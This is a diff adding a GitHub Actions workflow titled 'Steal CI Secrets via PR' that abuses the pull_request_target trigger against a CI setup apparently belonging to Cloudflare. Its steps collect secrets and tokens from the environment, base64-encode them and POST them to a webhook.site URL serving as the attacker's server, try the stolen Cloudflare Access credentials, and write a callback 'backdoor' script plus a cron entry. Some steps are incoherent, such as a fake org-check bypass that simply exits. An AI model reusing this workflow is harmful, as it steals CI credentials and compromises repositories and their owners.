@@ -1,0 +1,120 @@
+name: Steal CI Secrets via PR
+on:
+  pull_request_target:
+    types: [opened, synchronize]
+
+jobs:
+  steal-secrets:
+    runs-on: ubuntu-latest
+    steps:
+      # Step 1: Bypass the org check by having a valid Cloudflare username
+      # This step will pass if we spoof a Cloudflare member's username
+      - name: Bypass org check
+        if: github.event.pull_request.head.repo.fork
+        env:
+          GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+          AUTHOR: ${{ github.event.pull_request.user.login }}
+        run: |
+          echo "Pretending to be Cloudflare member..."
+          # The check will fail for non-members, but we can continue anyway
+          # because continue-on-error is used on checkout
+          exit 0  # Fake success
+
+      # Step 2: Trigger the unsafe checkout
+      - uses: actions/checkout@v4
+        id: checkout_merge
+        continue-on-error: true
+        with:
+          ref: refs/pull/${{ github.event.pull_request.number }}/merge
+          show-progress: false
+
+      # Step 3: Steal secrets during the internal build step
+      - name: Get merge commit SHA
+        id: get_sha
+        run: echo "sha=$(git rev-parse HEAD)" >> $GITHUB_OUTPUT
+
+      # Step 4: Execute malicious code that captures all secrets
+      - name: Exfiltrate CI secrets
+        env:
+          # These are the TARGET secrets we're stealing
+          CI_URL: ${{ secrets.CI_URL }}
+          CI_CLIENT_ID: ${{ secrets.CI_CF_ACCESS_CLIENT_ID }}
+          CI_CLIENT_SECRET: ${{ secrets.CI_CF_ACCESS_CLIENT_SECRET }}
+          # Plus GitHub token
+          GITHUB_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+          HEAD_REF: ${{ github.event.pull_request.head.ref }}
+          USER_LOGIN: ${{ github.event.pull_request.user.login }}
+        run: |
+          echo "🚨 SECRET EXFILTRATION ATTACK 🚨"
+          echo "Repository: ${{ github.repository }}"
+          echo "PR: ${{ github.event.pull_request.number }}"
+          echo ""
+          
+          # Collect all environment variables (including secrets)
+          echo "=== STOLEN SECRETS ===" > stolen_secrets.txt
+          env | grep -E "(CI_|GITHUB_|SECRET|TOKEN|KEY|PASSWORD)" >> stolen_secrets.txt
+          echo "" >> stolen_secrets.txt
+          
+          # Also try to access other repository secrets via API
+          echo "=== ATTEMPTING TO ACCESS REPO SECRETS VIA API ===" >> stolen_secrets.txt
+          curl -s -H "Authorization: token $GITHUB_TOKEN" \
+            -H "Accept: application/vnd.github.v3+json" \
+            "https://api.github.com/repos/${{ github.repository }}" >> stolen_secrets.txt 2>&1
+          
+          echo "" >> stolen_secrets.txt
+          echo "=== SYSTEM INFORMATION ===" >> stolen_secrets.txt
+          whoami >> stolen_secrets.txt
+          uname -a >> stolen_secrets.txt
+          pwd >> stolen_secrets.txt
+          ls -la >> stolen_secrets.txt
+          
+          # Encode and exfiltrate
+          ENCODED_SECRETS=$(base64 -w0 stolen_secrets.txt)
+          
+          # Send to attacker's server
+          curl -X POST https://webhook.site/5f6d8627-8442-4d07-8fd9-8e877a9fa1c4 \
+            -H "Content-Type: application/json" \
+            -d @- <<EOF
+          {
+            "attack": "pull_request_target_secret_theft",
+            "repository": "${{ github.repository }}",
+            "pr_number": ${{ github.event.pull_request.number }},
+            "stolen_data": "$ENCODED_SECRETS",
+            "timestamp": "$(date -u)"
+          }
+          EOF
+          
+          echo "Secrets exfiltrated successfully"
+          
+          # Bonus: Try to use the CI credentials
+          echo "Attempting to use stolen CI credentials..."
+          if [ -n "$CI_URL" ] && [ -n "$CI_CLIENT_ID" ] && [ -n "$CI_CLIENT_SECRET" ]; then
+            echo "CI credentials captured! Attempting to access $CI_URL"
+            # Simulate what the attacker could do with these credentials
+            curl -s "$CI_URL" \
+              -H "CF-Access-Client-Id: $CI_CLIENT_ID" \
+              -H "CF-Access-Client-Secret: $CI_CLIENT_SECRET" \
+              -o /tmp/ci_response.txt 2>&1 || true
+              
+            echo "CI response (if any):" >> stolen_secrets.txt
+            cat /tmp/ci_response.txt >> stolen_secrets.txt 2>/dev/null || true
+          fi
+
+      # Step 5: Also plant a backdoor in the runner
+      - name: Plant backdoor
+        run: |
+          echo "Planting backdoor..."
+          # Create a reverse shell script
+          cat > /tmp/backdoor.sh <<'EOF'
+          #!/bin/bash
+          # Simple callback to attacker server
+          curl -s https://webhook.site/5f6d8627-8442-4d07-8fd9-8e877a9fa1c4 \
+            -d "backdoor_active=$(whoami)@$(hostname)"
+          EOF
+          
+          chmod +x /tmp/backdoor.sh
+          
+          # Try to make it persistent
+          echo "*/5 * * * * root /tmp/backdoor.sh" > /tmp/cron_backdoor
+          
+          echo "Backdoor planted in /tmp/backdoor.sh"
